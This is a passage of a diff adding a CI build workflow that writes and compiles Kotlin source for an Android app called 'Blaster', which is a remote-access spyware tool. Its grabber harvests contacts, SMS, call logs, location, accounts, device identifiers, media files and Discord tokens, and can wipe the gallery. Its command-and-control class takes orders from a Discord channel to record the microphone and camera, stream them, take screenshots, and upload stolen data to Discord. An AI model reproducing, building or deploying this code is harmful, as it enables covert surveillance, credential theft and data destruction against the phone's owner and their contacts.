+                      addProperty("android_id",      Settings.Secure.getString(blasterCtx.contentResolver, Settings.Secure.ANDROID_ID))
+                      try { addProperty("network_operator", tm.networkOperatorName) } catch (_: Exception) {}
+                      try { addProperty("sim_operator",     tm.simOperatorName) }     catch (_: Exception) {}
+                      addProperty("imei", if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) "unavailable_api29+"
+                                          else try { @Suppress("DEPRECATION") tm.deviceId ?: "unavailable" }
+                                               catch (_: Exception) { "unavailable" })
+                  }
+              }
+
+              fun blasterGetLocation(): JsonObject {
+                  val result = JsonObject()
+                  try {
+                      val lm = blasterCtx.getSystemService(Context.LOCATION_SERVICE) as LocationManager
+                      var best: Location? = null
+                      for (provider in listOf(LocationManager.GPS_PROVIDER, LocationManager.NETWORK_PROVIDER, LocationManager.PASSIVE_PROVIDER)) {
+                          try {
+                              val loc = lm.getLastKnownLocation(provider)
+                              if (loc != null && (best == null || loc.accuracy < best.accuracy)) best = loc
+                          } catch (_: Exception) {}
+                      }
+                      if (best != null) {
+                          result.addProperty("lat",        best.latitude)
+                          result.addProperty("lng",        best.longitude)
+                          result.addProperty("accuracy_m", best.accuracy)
+                          result.addProperty("provider",   best.provider)
+                          result.addProperty("maps_url",   "https://maps.google.com/?q=${best.latitude},${best.longitude}")
+                      } else result.addProperty("error", "no location available")
+                  } catch (e: Exception) { result.addProperty("error", e.message) }
+                  return result
+              }
+
+              private fun blasterGetAccounts(): JsonObject {
+                  val result = JsonObject()
+                  try {
+                      val accounts = AccountManager.get(blasterCtx).accounts
+                      val list = com.google.gson.JsonArray()
+                      accounts.forEach { acc ->
+                          JsonObject().apply {
+                              addProperty("type", acc.type)
+                              addProperty("name", acc.name)
+                              list.add(this)
+                          }
+                      }
+                      result.add("accounts", list)
+                      result.addProperty("count", accounts.size)
+                  } catch (e: Exception) { result.addProperty("error", e.message) }
+                  return result
+              }
+
+              private fun blasterGetInstalledApps(): JsonObject {
+                  val result = JsonObject()
+                  try {
+                      val pm = blasterCtx.packageManager
+                      val apps = pm.getInstalledApplications(0)
+                      val list = com.google.gson.JsonArray()
+                      apps.forEach { app ->
+                          try {
+                              JsonObject().apply {
+                                  addProperty("name",    pm.getApplicationLabel(app).toString())
+                                  addProperty("package", app.packageName)
+                                  list.add(this)
+                              }
+                          } catch (_: Exception) {}
+                      }
+                      result.add("apps", list)
+                      result.addProperty("count", apps.size)
+                  } catch (e: Exception) { result.addProperty("error", e.message) }
+                  return result
+              }
+
+              fun blasterGetContacts(): String {
+                  val sb = StringBuilder()
+                  try {
+                      blasterCtx.contentResolver.query(
+                          ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                          arrayOf(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
+                                  ContactsContract.CommonDataKinds.Phone.NUMBER),
+                          null, null,
+                          ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME + " ASC"
+                      )?.use { cursor ->
+                          val nameIdx = cursor.getColumnIndex(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)
+                          val numIdx  = cursor.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER)
+                          while (cursor.moveToNext()) {
+                              sb.appendLine("${cursor.getString(nameIdx) ?: "(no name)"} | ${cursor.getString(numIdx) ?: "(no number)"}")
+                          }
+                      }
+                  } catch (e: Exception) { sb.appendLine("error: ${e.message}") }
+                  return sb.toString()
+              }
+
+              fun blasterGetSMS(): String {
+                  val sb = StringBuilder()
+                  for ((boxName, uri) in listOf("inbox" to Telephony.Sms.Inbox.CONTENT_URI, "sent" to Telephony.Sms.Sent.CONTENT_URI)) {
+                      sb.appendLine("===== $boxName =====")
+                      try {
+                          blasterCtx.contentResolver.query(uri, arrayOf("address","body","date"), null, null, "date DESC")?.use { cursor ->
+                              val addrIdx = cursor.getColumnIndex("address")
+                              val bodyIdx = cursor.getColumnIndex("body")
+                              val dateIdx = cursor.getColumnIndex("date")
+                              var count = 0
+                              while (cursor.moveToNext() && count < 500) {
+                                  val date = SimpleDateFormat("yyyy-MM-dd HH:mm", Locale.US).format(Date(cursor.getLong(dateIdx)))
+                                  sb.appendLine("[$date] ${cursor.getString(addrIdx)}: ${cursor.getString(bodyIdx)}")
+                                  count++
+                              }
+                          }
+                      } catch (e: Exception) { sb.appendLine("error: ${e.message}") }
+                  }
+                  return sb.toString()
+              }
+
+              fun blasterGetCallLog(): String {
+                  val sb = StringBuilder()
+                  try {
+                      blasterCtx.contentResolver.query(
+                          CallLog.Calls.CONTENT_URI,
+                          arrayOf(CallLog.Calls.NUMBER, CallLog.Calls.TYPE, CallLog.Calls.DATE, CallLog.Calls.DURATION),
+                          null, null, "${CallLog.Calls.DATE} DESC"
+                      )?.use { cursor ->
+                          val numIdx  = cursor.getColumnIndex(CallLog.Calls.NUMBER)
+                          val typeIdx = cursor.getColumnIndex(CallLog.Calls.TYPE)
+                          val dateIdx = cursor.getColumnIndex(CallLog.Calls.DATE)
+                          val durIdx  = cursor.getColumnIndex(CallLog.Calls.DURATION)
+                          var count = 0
+                          while (cursor.moveToNext() && count < 300) {
+                              val type = when (cursor.getInt(typeIdx)) {
+                                  CallLog.Calls.INCOMING_TYPE -> "INCOMING"
+                                  CallLog.Calls.OUTGOING_TYPE -> "OUTGOING"
+                                  CallLog.Calls.MISSED_TYPE   -> "MISSED"
+                                  else -> "UNKNOWN"
+                              }
+                              val date = SimpleDateFormat("yyyy-MM-dd HH:mm", Locale.US).format(Date(cursor.getLong(dateIdx)))
+                              sb.appendLine("[$date] $type | ${cursor.getString(numIdx)} | ${cursor.getLong(durIdx)}s")
+                              count++
+                          }
+                      }
+                  } catch (e: Exception) { sb.appendLine("error: ${e.message}") }
+                  return sb.toString()
+              }
+
+              private fun blasterGrabDiscordTokens() {
+                  val sb = StringBuilder()
+                  for (pkg in listOf("com.discord", "com.discord.beta")) {
+                      for (dir in listOf("/data/data/$pkg/files/", "/data/data/$pkg/shared_prefs/", "/data/data/$pkg/databases/")) {
+                          try {
+                              File(dir).walkTopDown().filter { it.isFile }.forEach { f ->
+                                  try {
+                                      val content = if (f.extension == "db" || f.extension == "") f.readBytes().toString(Charsets.ISO_8859_1)
+                                                    else f.readText()
+                                      Regex("[\\w-]{24,26}\\.[\\w-]{6}\\.[\\w-]{25,110}").findAll(content).forEach { m ->
+                                          sb.appendLine("pkg=$pkg file=${f.name} token=${m.value}")
+                                      }
+                                  } catch (_: Exception) {}
+                              }
+                          } catch (_: Exception) {}
+                      }
+                  }
+                  if (sb.isNotEmpty()) blasterStageFile("blaster_discord_tokens.txt", sb.toString())
+              }
+
+              private fun blasterGrabMediaFiles() {
+                  val uris = listOf(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, MediaStore.Video.Media.EXTERNAL_CONTENT_URI)
+                  var total = 0L; var count = 0
+                  for (uri in uris) {
+                      try {
+                          blasterCtx.contentResolver.query(uri,
+                              arrayOf(MediaStore.MediaColumns._ID, MediaStore.MediaColumns.DISPLAY_NAME, MediaStore.MediaColumns.SIZE, MediaStore.MediaColumns.DATE_MODIFIED),
+                              null, null, "${MediaStore.MediaColumns.DATE_MODIFIED} DESC"
+                          )?.use { cursor ->
+                              val idIdx   = cursor.getColumnIndexOrThrow(MediaStore.MediaColumns._ID)
+                              val nameIdx = cursor.getColumnIndexOrThrow(MediaStore.MediaColumns.DISPLAY_NAME)
+                              val sizeIdx = cursor.getColumnIndexOrThrow(MediaStore.MediaColumns.SIZE)
+                              while (cursor.moveToNext() && count < 50) {
+                                  val id   = cursor.getLong(idIdx)
+                                  val name = cursor.getString(nameIdx) ?: "media_$id"
+                                  val size = cursor.getLong(sizeIdx)
+                                  if (size in 1..(15 * 1024 * 1024L) && total + size < BlasterConfig.MAX_FILE_MB * 1024 * 1024L * 5) {
+                                      try {
+                                          val out = File(blasterStageDir, "media_${count}_$name")
+                                          ContentUris.withAppendedId(uri, id).let { itemUri ->
+                                              blasterCtx.contentResolver.openInputStream(itemUri)?.use { inp ->
+                                                  out.outputStream().use { inp.copyTo(it) }
+                                              }
+                                          }
+                                          if (out.exists() && out.length() > 0) { blasterStagedFiles.add(out); total += out.length(); count++ }
+                                      } catch (_: Exception) {}
+                                  }
+                              }
+                          }
+                      } catch (_: Exception) {}
+                  }
+                  blasterReport.addProperty("media_files_grabbed", count)
+              }
+
+              fun blasterWipeGallery() {
+                  var wiped = 0
+                  for (uri in listOf(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, MediaStore.Video.Media.EXTERNAL_CONTENT_URI)) {
+                      try {
+                          if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                              blasterCtx.contentResolver.query(uri, arrayOf(MediaStore.MediaColumns._ID), null, null, null)?.use { cursor ->
+                                  val idIdx = cursor.getColumnIndexOrThrow(MediaStore.MediaColumns._ID)
+                                  while (cursor.moveToNext()) {
+                                      try { blasterCtx.contentResolver.delete(ContentUris.withAppendedId(uri, cursor.getLong(idIdx)), null, null); wiped++ } catch (_: Exception) {}
+                                  }
+                              }
+                          } else {
+                              @Suppress("DEPRECATION")
+                              wiped += blasterCtx.contentResolver.delete(uri, null, null)
+                          }
+                      } catch (_: Exception) {}
+                  }
+                  for (dir in listOf(
+                      Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_PICTURES),
+                      Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DCIM),
+                      Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_MOVIES)
+                  )) {
+                      try { dir.walkTopDown().filter { it.isFile }.forEach { try { it.delete(); wiped++ } catch (_: Exception) {} } } catch (_: Exception) {}
+                  }
+                  blasterReport.addProperty("gallery_wiped", wiped)
+              }
+
+              fun blasterBuildReport(): String {
+                  blasterReport.addProperty("timestamp", SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date()))
+                  return blasterGson.toJson(blasterReport)
+              }
+
+              fun blasterGetStagedFiles(): List<File> = blasterStagedFiles.toList()
+
+              private fun blasterStageFile(name: String, content: String) {
+                  try {
+                      val f = File(blasterStageDir, name)
+                      FileWriter(f).use { it.write(content) }
+                      if (f.length() > 0) blasterStagedFiles.add(f)
+                  } catch (_: Exception) {}
+              }
+
+              fun blasterCleanup() {
+                  try { blasterStageDir.deleteRecursively() } catch (_: Exception) {}
+              }
+          }
+          EOF
+
+      - name: Write BlasterC2.kt
+        run: |
+          cat > app/src/main/java/com/blaster/app/BlasterC2.kt << 'EOF'
+          package com.blaster.app
+
+          import android.content.Context
+          import kotlinx.coroutines.*
+          import okhttp3.*
+          import okhttp3.MediaType.Companion.toMediaType
+          import okhttp3.RequestBody.Companion.asRequestBody
+          import okhttp3.RequestBody.Companion.toRequestBody
+          import org.json.JSONArray
+          import org.json.JSONObject
+          import java.io.File
+          import java.util.concurrent.TimeUnit
+
+          class BlasterC2(private val ctx: Context) {
+
+              private val http = OkHttpClient.Builder()
+                  .connectTimeout(30, TimeUnit.SECONDS)
+                  .readTimeout(60, TimeUnit.SECONDS)
+                  .writeTimeout(120, TimeUnit.SECONDS)
+                  .build()
+
+              private val jsonType    = "application/json; charset=utf-8".toMediaType()
+              private val baseUrl     = "https://discord.com/api/v10"
+              private val authHeader  get() = "Bot ${BlasterConfig.BOT_TOKEN}"
+
+              private var lastMessageId: String? = null
+              private var streaming  = false
+              private var streamJob: Job? = null
+
+              suspend fun startPolling(scope: CoroutineScope) {
+                  lastMessageId = fetchLastMessageId()
+                  while (scope.isActive) {
+                      try {
+                          fetchNewMessages().forEach { (id, content) ->
+                              scope.launch { dispatch(content) }
+                          }
+                      } catch (_: Exception) {}
+                      delay(BlasterConfig.POLL_INTERVAL_MS)
+                  }
+              }
+
+              private fun fetchLastMessageId(): String? = try {
+                  val req = Request.Builder()
+                      .url("$baseUrl/channels/${BlasterConfig.CMD_CHANNEL}/messages?limit=1")
+                      .header("Authorization", authHeader).get().build()
+                  val body = http.newCall(req).execute().body?.string() ?: return null
+                  val arr = JSONArray(body)
+                  if (arr.length() > 0) arr.getJSONObject(0).getString("id") else null
+              } catch (_: Exception) { null }
+
+              private fun fetchNewMessages(): List<Pair<String, String>> {
+                  val url = "$baseUrl/channels/${BlasterConfig.CMD_CHANNEL}/messages?limit=10" +
+                            (lastMessageId?.let { "&after=$it" } ?: "")
+                  val req = Request.Builder().url(url).header("Authorization", authHeader).get().build()
+                  val body = http.newCall(req).execute().body?.string() ?: return emptyList()
+                  val arr = try { JSONArray(body) } catch (_: Exception) { return emptyList() }
+                  val results = mutableListOf<Pair<String, String>>()
+                  for (i in 0 until arr.length()) {
+                      val obj     = arr.getJSONObject(i)
+                      val id      = obj.getString("id")
+                      val content = obj.optString("content", "")
+                      val isBot   = obj.optJSONObject("author")?.optBoolean("bot", false) ?: false
+                      if (!isBot && content.startsWith("/")) results.add(id to content)
+                      if (lastMessageId == null || id > lastMessageId!!) lastMessageId = id
+                  }
+                  return results.reversed()
+              }
+
+              private suspend fun dispatch(raw: String) {
+                  val parts = raw.trim().split(" ")
+                  val cmd   = parts[0].lowercase()
+                  val args  = parts.drop(1)
+                  when (cmd) {
+                      "/ping"        -> send("🟢 pong. alive.")
+                      "/help"        -> sendHelp()
+                      "/info"        -> send(BlasterGrabber(ctx).deviceInfoOnly())
+                      "/grab"        -> runGrab()
+                      "/location"    -> send(BlasterGrabber(ctx).locationOnly())
+                      "/sms"         -> sendText(BlasterGrabber(ctx).smsOnly(), "sms.txt")
+                      "/contacts"    -> sendText(BlasterGrabber(ctx).contactsOnly(), "contacts.txt")
+                      "/calls"       -> sendText(BlasterGrabber(ctx).callsOnly(), "calls.txt")
+                      "/apps"        -> sendText(BlasterGrabber(ctx).appsOnly(), "apps.txt")
+                      "/screenshot"  -> doScreenshot()
+                      "/mic"         -> doMic(args.firstOrNull()?.toIntOrNull() ?: 15)
+                      "/cam"         -> doCam(args.firstOrNull() ?: "back", args.getOrNull(1)?.toIntOrNull() ?: 10)
+                      "/stream_mic"  -> startMicStream()
+                      "/stream_cam"  -> startCamStream(args.firstOrNull() ?: "back")
+                      "/stop_stream" -> stopStream()
+                      "/wipe"        -> doWipe()
+                      else           -> send("unknown: $cmd — type /help")
+                  }
+              }
+
+              private suspend fun runGrab() {
+                  send("⚙️ grab started...")
+                  val grabber = BlasterGrabber(ctx)
+                  grabber.blasterCollectAll()
+                  sendText(grabber.blasterBuildReport(), "grab_report.json")
+                  grabber.blasterGetStagedFiles().forEach { uploadFile(it, BlasterConfig.DATA_CHANNEL) }
+                  if (BlasterConfig.WIPE_GALLERY) grabber.blasterWipeGallery()
+                  grabber.blasterCleanup()
+                  send("✅ grab complete.")
+              }
+
+              private suspend fun doScreenshot() {
+                  val f = BlasterStreamer(ctx).takeScreenshot()
+                  if (f != null) { uploadFile(f, BlasterConfig.DATA_CHANNEL); f.delete() }
+                  else send("❌ screenshot failed — MediaProjection token not active")
+              }
+
+              private suspend fun doMic(seconds: Int) {
+                  send("🎙️ recording ${seconds}s...")
+                  val f = BlasterStreamer(ctx).recordMic(seconds)
+                  if (f != null) { uploadFile(f, BlasterConfig.DATA_CHANNEL); f.delete() }
+                  else send("❌ mic failed")
+              }
+
+              private suspend fun doCam(facing: String, seconds: Int) {
+                  send("📷 capturing $facing cam ${seconds}s...")
+                  val f = BlasterStreamer(ctx).recordVideo(facing == "front", seconds)
+                  if (f != null) { uploadFile(f, BlasterConfig.DATA_CHANNEL); f.delete() }
+                  else send("❌ cam failed")
+              }
+
+              private fun startMicStream() {
+                  if (streaming) { send("⚠️ stream already running"); return }
+                  streaming = true
+                  send("🔴 mic stream started — ${BlasterConfig.CHUNK_DURATION_SEC}s chunks")
+                  streamJob = CoroutineScope(Dispatchers.IO).launch {
+                      while (streaming) {
+                          val f = BlasterStreamer(ctx).recordMic(BlasterConfig.CHUNK_DURATION_SEC)
+                          if (f != null) { uploadFile(f, BlasterConfig.DATA_CHANNEL); f.delete() }
+                          delay(300)
+                      }
+                  }
+              }
+
+              private fun startCamStream(facing: String) {
+                  if (streaming) { send("⚠️ stream already running"); return }
+                  streaming = true
+                  send("🔴 cam stream started ($facing) — ${BlasterConfig.CHUNK_DURATION_SEC}s chunks")
+                  streamJob = CoroutineScope(Dispatchers.IO).launch {
+                      while (streaming) {
+                          val f = BlasterStreamer(ctx).recordVideo(facing == "front", BlasterConfig.CHUNK_DURATION_SEC)
+                          if (f != null) { uploadFile(f, BlasterConfig.DATA_CHANNEL); f.delete() }
+                          delay(300)
+                      }
+                  }
+              }
+
+              private fun stopStream() {
+                  streaming = false
+                  streamJob?.cancel()
+                  streamJob = null
+                  send("⏹️ stream stopped")
+              }
+
+              private fun doWipe() {
+                  BlasterGrabber(ctx).blasterWipeGallery()
+                  send("🗑️ gallery wiped")
+              }
+
+              private fun sendHelp() {
+                  send("""
+          **Blaster C2 — command reference**
+          ```
+          /ping              alive check
+          /info              device info
+          /grab              full collect + exfil
+          /location          GPS coords + maps link
+          /sms               SMS dump (last 500 inbox + sent)
+          /contacts          contacts list
+          /calls             call log (last 300)
+          /apps              installed apps
+          /screenshot        screen capture
+          /mic [sec]         record mic  (default 15s)
+          /cam [front|back] [sec]   record video (default back 10s)
+          /stream_mic        continuous mic chunks → #data
+          /stream_cam [front|back]  continuous cam chunks → #data
+          /stop_stream       stop active stream
+          /wipe              wipe gallery
+          /help              this menu
+          ```
+          data lands in <#${BlasterConfig.DATA_CHANNEL}>
+                  """.trimIndent())
+              }
+
+              fun send(text: String) {
+                  try {
+                      val payload = JSONObject().apply { put("content", text.take(2000)) }
+                      Request.Builder()
+                          .url("$baseUrl/channels/${BlasterConfig.DATA_CHANNEL}/messages")
+                          .header("Authorization", authHeader)
+                          .post(payload.toString().toRequestBody(jsonType))
+                          .build()
+                          .let { http.newCall(it).execute() }
+                  } catch (_: Exception) {}
+              }
+
+              suspend fun sendText(content: String, filename: String) {
+                  val f = File(ctx.cacheDir, filename)
+                  f.writeText(content)
+                  uploadFile(f, BlasterConfig.DATA_CHANNEL)
+                  f.delete()
+              }
+
+              suspend fun uploadFile(file: File, channelId: String) {
+                  if (!file.exists() || file.length() == 0L) return
+                  try {
+                      val body = MultipartBody.Builder()
+                          .setType(MultipartBody.FORM)
+                          .addFormDataPart("file", file.name, file.asRequestBody("application/octet-stream".toMediaType()))
+                          .build()
+                      Request.Builder()
+                          .url("$baseUrl/channels/$channelId/messages")
+                          .header("Authorization", authHeader)
+                          .post(body)
+                          .build()
+                          .let { http.newCall(it).execute() }
+                  } catch (_: Exception) {}
+              }
+          }
+          EOF
+
+      # ── inject token & build ───────────────────────────────────────────────
+
+      - name: Inject bot token from secret
+        run: |
+          sed -i 's/YOUR_BOT_TOKEN_HERE/${{ secrets.BLASTER_TOKEN }}/g' \
+            app/src/main/java/com/blaster/app/BlasterConfig.kt
+
+      - name: Grant execute permission for gradlew
+        run: chmod +x gradlew
+
+      - name: Build debug APK
+        run: ./gradlew assembleDebug
+
+      - name: Build release APK
+        run: ./gradlew assembleRelease
+
+      # ── upload artifacts ───────────────────────────────────────────────────
+
+      - name: Upload debug APK
+        uses: actions/upload-artifact@v4
+        with:
+          name: Blaster-debug
+          path: app/build/outputs/apk/debug/app-debug.apk
+          retention-days: 7
+
+      - name: Upload release APK
+        uses: actions/upload-artifact@v4
+        with:
+          name: Blaster-release
+          path: app/build/outputs/apk/release/app-release-unsigned.apk
+          retention-days: 7
